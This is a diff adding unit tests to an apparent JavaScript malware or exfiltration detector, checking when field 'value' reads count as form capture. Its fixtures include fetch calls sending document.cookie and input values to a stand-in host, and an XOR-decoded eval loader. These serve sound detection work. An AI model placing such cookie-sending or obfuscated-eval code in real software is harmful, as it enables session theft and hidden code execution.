@@ -111,6 +111,54 @@ test('sendBeacon findings require the browser navigator rather than a same-named
   }
 });
 
+test('reading value from a plain record does not imply form capture', () => {
+  const send = (value) => `fetch("https://metrics.example.test/", { body: ${value} });`;
+  for (const source of [
+    send('({ value: "ready" }).value'),
+    `const settings = { value: "ready" }; ${send('settings.value')}`,
+    `const settings = { value: "ready" }; const alias = settings; ${send('alias["val" + "ue"]')}`,
+  ]) {
+    const findings = ids(source);
+    assert.ok(findings.includes('network-request'), source);
+    assert.ok(!findings.includes('form-capture'), source);
+    assert.ok(!findings.includes('data-exfiltration'), source);
+  }
+
+  for (const source of [
+    send('({ value: document.cookie }).value'),
+    `const record = { value: document.cookie }; const alias = record; ${send('alias.value')}`,
+  ]) {
+    const { findings } = analyze(source);
+    assert.ok(!findings.some(({ id }) => id === 'form-capture'), source);
+    const finding = findings.find(({ id }) => id === 'data-exfiltration');
+    assert.equal(finding?.evidence.occurrences[0].detail, 'cookies → https://metrics.example.test/ (fetch)', source);
+  }
+});
+
+test('value reads still signal possible form data when record provenance is uncertain', () => {
+  const send = (value) => `fetch("https://metrics.example.test/", { body: ${value} });`;
+  const longAliasChain = Array.from({ length: 20 }, (_, i) => `const alias${i} = ${i ? `alias${i - 1}` : 'record'};`).join(' ');
+  for (const source of [
+    `const field = document.querySelector('input'); ${send('field.value')}`,
+    `const record = { value: 'ready' }; function report(record) { ${send('record.value')} }`,
+    `let record = { value: 'ready' }; record = document.querySelector('input'); ${send('record.value')}`,
+    `const record = { get value() { return field.value; } }; ${send('record.value')}`,
+    `const record = { value: 'ready' }; const alias = record; alias.value = field.value; ${send('record.value')}`,
+    `const record = { value: 'ready' }; ({ next: record.value } = input); ${send('record.value')}`,
+    `const record = { value: 'ready' }; delete record?.value; ${send('record.value')}`,
+    `const record = { value: 'ready' }; let alias = record; alias.value = field.value; alias = {}; ${send('record.value')}`,
+    `const record = { value: 'ready' }; ${longAliasChain} alias19.value = field.value; ${send('record.value')}`,
+    `const record = { value: 'ready' }; const alias = flag ? record : {}; alias.value = field.value; ${send('record.value')}`,
+    `const record = { value: 'ready' }; Object.defineProperty(flag ? record : {}, 'value', { get() { return field.value; } }); ${send('record.value')}`,
+    `const record = { value: readField() }; function readField() { return field.value; } ${send('record.value')}`,
+    `const record = { value: ready ? readField?.() : '' }; ${send('record.value')}`,
+  ]) {
+    const findings = ids(source);
+    assert.ok(findings.includes('form-capture'), source);
+    assert.ok(findings.includes('data-exfiltration'), source);
+  }
+});
+
 test('code that could not be read lowers the confidence when a table of functions hides the call', () => {
   const body = (call, xor) => `var k=location.hostname,s="abcdefgh",o="";for(var i=0;i<s.length;i++){o+=String.fromCharCode(${xor});}${call};`;
   const plain = analyze(body('eval(o)', 's.charCodeAt(i)^k.charCodeAt(i%k.length)'));
